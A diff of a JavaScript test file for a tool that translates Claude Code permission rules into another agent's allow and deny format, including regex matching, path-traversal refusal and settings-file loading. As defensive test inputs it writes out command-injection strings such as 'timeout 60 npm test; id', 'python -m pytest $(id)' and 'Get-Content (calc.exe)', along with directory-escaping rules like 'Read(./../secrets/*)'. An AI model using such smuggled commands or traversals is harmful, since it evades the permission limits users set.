-  assert.ok(denyBash.translated?.startsWith('command(regex:'));
+  const denyBash = denyLinux('Bash(sudo bash:*)');
+  assert.ok(restrictMatches(denyBash, 'sudo bash -c id'));
 
-  const psAllow = allow('PowerShell(Get-Content *)').translated;
-  const psRe = new RegExp(psAllow.slice('command(regex:'.length, -1));
+  const psRe = regexOf(allowLinux('PowerShell(Get-Content *)').translated);
   assert.equal(psRe.test('Get-Content notes.txt'), true);
   assert.equal(psRe.test('Get-Content (calc.exe)'), false, 'a subexpression must not match an allow wildcard');
   assert.equal(psRe.test('Get-Content {calc.exe}'), false, 'a script block must not match an allow wildcard');
+  assert.equal(psRe.test('Get-Content $env:X'), false, 'a variable must not match an allow wildcard');
 
   for (const rule of ['Edit(../sibling/**)', 'Edit(src/../../x)', 'Read(./../secrets/*)', 'Read(~/../other/*)']) {
-    const res = allow(rule);
+    const res = allowLinux(rule);
     assert.equal(res.translated, null, `${rule} climbs out of its base and must be refused`);
     assert.equal(res.blocked, true);
   }
-  assert.equal(allow('Edit(src/../lib/x.ts)').translated, 'write_file(src/../lib/x.ts)', 'a .. that stays inside the base is allowed');
-  assert.equal(
-    translateClaudePermissionRule('Edit(../sibling/**)', { platform: 'linux', listKind: 'deny' }).translated,
-    'write_file(../sibling/**)',
-    'deny rules may name paths outside the base',
-  );
+  assert.equal(allowLinux('Edit(src/../lib/x.ts)').translated, 'write_file(/home/u/proj/lib/x.ts)', 'a .. that stays inside the base is allowed');
+  assert.equal(denyLinux('Edit(../sibling/**)').translated, 'write_file(/home/u/sibling)', 'deny rules may name paths outside the base');
+});
+
+test('allow rules that name the launcher and the program translate, and interpreter wildcards stay refused', () => {
+  const timeoutRule = allowLinux('Bash(timeout 60 npm test:*)');
+  assert.equal(timeoutRule.translated, `command(regex:^timeout 60 npm test(?: ${ARG}*)?$)`);
+  const timeoutRe = regexOf(timeoutRule.translated);
+  assert.equal(timeoutRe.test('timeout 60 npm test -- --grep x'), true);
+  assert.equal(timeoutRe.test('timeout 60 bash -c id'), false);
+  assert.equal(timeoutRe.test('timeout 60 npm test; id'), false);
+
+  const pytest = allowLinux('Bash(python -m pytest:*)');
+  assert.equal(pytest.translated, `command(regex:^python -m pytest(?: ${ARG}*)?$)`);
+  const pytestRe = regexOf(pytest.translated);
+  assert.equal(pytestRe.test('python -m pytest -q tests/'), true);
+  assert.equal(pytestRe.test('python -c id'), false);
+  assert.equal(pytestRe.test('python -m pytest $(id)'), false);
+
+  for (const rule of ['Bash(node:*)', 'Bash(node *)', 'Bash(python3:*)', 'Bash(deno:*)', 'Bash(ruby *)']) {
+    const res = allowLinux(rule);
+    assert.equal(res.blocked, true, rule);
+    assert.match(res.reason, /the wildcard reaches what runs/, `${rule}: ${res.reason}`);
+  }
+  for (const rule of ['Bash(node -e x)', 'Bash(python -c x)', 'Bash(bash -c id)']) {
+    assert.match(allowLinux(rule).reason, /inline|code/i, rule);
+  }
+  assert.match(allowLinux('Bash(b*)').reason, /wildcard in the program name/);
+});
+
+test('loadClaudePermissions reads modes, settings sources and malformed files as documented', async () => {
+  assert.deepEqual(loadClaudePermissions({ mode: ' OFF ' }), { mode: 'off', allow: [], ask: [], deny: [], sources: [], warnings: [] });
+  assert.throws(() => loadClaudePermissions({ mode: 'widen' }), /Invalid sync-claude-permissions mode "widen"/);
+
+  await withTempDir(async (dir) => {
+    const configDir = path.join(dir, 'config');
+    const projectDir = path.join(dir, 'proj');
+    const programData = path.join(dir, 'programdata');
+    fs.mkdirSync(configDir, { recursive: true });
+    fs.mkdirSync(path.join(projectDir, '.claude'), { recursive: true });
+    fs.mkdirSync(path.join(programData, 'ClaudeCode'), { recursive: true });
+    const userFile = path.join(configDir, 'settings.json');
+    const userLocal = path.join(configDir, 'settings.local.json');
+    const projectFile = path.join(projectDir, '.claude', 'settings.json');
+    const projectLocal = path.join(projectDir, '.claude', 'settings.local.json');
+    const managedFile = path.join(programData, 'ClaudeCode', 'managed-settings.json');
+    fs.writeFileSync(userFile, JSON.stringify({ permissions: { allow: ['Bash(git status)'], deny: [] } }), 'utf8');
+    fs.writeFileSync(userLocal, '[1, 2]', 'utf8');
+    fs.writeFileSync(projectFile, JSON.stringify({ permissions: { allow: [], deny: ['Bash(rm *)'] } }), 'utf8');
+    fs.writeFileSync(projectLocal, '{not json', 'utf8');
+    fs.writeFileSync(managedFile, JSON.stringify({ permissions: { deny: ['Edit(/policy/**)'] } }), 'utf8');
+    const env = { CLAUDE_AGY_TEST_ISOLATED: '1', CLAUDE_CONFIG_DIR: configDir, ProgramData: programData };
+
+    const all = loadClaudePermissions({ cwd: projectDir, env, mode: 'all', platform: 'win32' });
+    assert.equal(all.mode, 'all');
+    assert.deepEqual(all.allow, ['command(regex:^git status$)'], 'CLAUDE_CONFIG_DIR names the user settings directory');
+    assert.ok(all.deny.includes('command(rm)'));
+    const managedDeny = translateClaudePermissionRule('Edit(/policy/**)', {
+      platform: 'win32', listKind: 'deny', cwd: projectDir, settingsDir: path.dirname(managedFile),
+    }).translatedAll;
+    for (const rule of managedDeny) assert.ok(all.deny.includes(rule), `managed /path anchors at its own directory: ${rule}`);
+    assert.deepEqual(all.sources, [userFile, projectFile, managedFile], 'files with only empty lists contribute nothing');
+    assert.ok(all.warnings.some((w) => w === `Invalid Claude settings file ${userLocal}: expected JSON object`));
+    assert.ok(all.warnings.some((w) => w.startsWith(`Malformed JSON in Claude settings file ${projectLocal}: `)));
+    assert.equal(all.warnings.some((w) => /Ignored 0/.test(w)), false, 'an empty project allow list is not reported');
+
+    const linux = loadClaudePermissions({ cwd: projectDir, env, mode: 'all', platform: 'linux' });
+    assert.equal(linux.sources.includes(managedFile), false, 'ProgramData is read only on Windows');
+
+    const defaults = loadClaudePermissions({ cwd: projectDir, env, platform: 'linux' });
+    assert.equal(defaults.mode, 'deny-ask');
+    assert.deepEqual(defaults.allow, []);
+
+    const noProject = loadClaudePermissions({ cwd: projectDir, env, mode: 'deny-ask', includeProjectSettings: false, platform: 'linux' });
+    assert.equal(noProject.deny.includes('command(rm)'), false);
+    assert.deepEqual(noProject.sources, []);
+
+    const readOnly = loadClaudePermissions({ cwd: projectDir, env, mode: 'all', readOnly: true, platform: 'linux' });
+    assert.deepEqual(readOnly.allow, []);
+    assert.ok(readOnly.warnings.includes('Ignored 1 Claude permissions.allow rule(s) because --read-only is active (only deny/ask rules were merged)'));
+  });
 });
